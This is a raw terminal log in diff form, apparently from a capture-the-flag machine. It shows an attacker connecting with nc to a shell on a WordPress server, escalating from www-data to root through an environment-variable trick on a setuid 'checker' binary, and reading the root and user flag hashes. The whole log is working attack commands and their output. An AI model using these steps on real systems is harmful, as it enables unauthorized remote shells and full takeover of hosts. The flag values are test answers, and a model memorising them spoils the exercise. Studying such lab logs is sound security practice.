@@ -1,0 +1,39 @@
+kali@kali ~> nc 10.113.155.84 4447
+bash: cannot set terminal process group (975): Inappropriate ioctl for device
+bash: no job control in this shell
+www-data@blog:/var/www/wordpress$ export admin=1
+export admin=1
+www-data@blog:/var/www/wordpress$ echo $admin
+echo $admin
+1
+www-data@blog:/var/www/wordpress$ cd /usr/sbin
+cd /usr/sbin
+www-data@blog:/usr/sbin$ ./checker
+./checker
+whoami
+root
+id
+uid=0(root) gid=33(www-data) groups=33(www-data)
+cd /root
+ls -lat
+total 60
+drwx------  6 root root  4096 May 28  2020 .
+-rw-------  1 root root 13291 May 28  2020 .viminfo
+-rw-------  1 root root   272 May 28  2020 .mysql_history
+-rw-r--r--  1 root root   215 May 27  2020 .wget-hsts
+-rw-r--r--  1 root root    33 May 26  2020 root.txt
+lrwxrwxrwx  1 root root     9 May 26  2020 .bash_history -> /dev/null
+drwxr-xr-x  3 root root  4096 May 26  2020 .local
+drwx------  3 root root  4096 May 26  2020 .gnupg
+drwx------  2 root root  4096 May 26  2020 .cache
+drwx------  2 root root  4096 May 25  2020 .ssh
+drwxr-xr-x 24 root root  4096 May 25  2020 ..
+-rw-r--r--  1 root root  3106 Apr  9  2018 .bashrc
+-rw-r--r--  1 root root   148 Aug 17  2015 .profile
+cat root.txt
+9a0b2b618bef9bfa7ac28c1353d9f318
+find / -name user.txt 2>/dev/null
+/home/bjoel/user.txt
+/media/usb/user.txt
+cat /media/usb/user.txt
+c8421899aae571f7af486492b71a8ab7
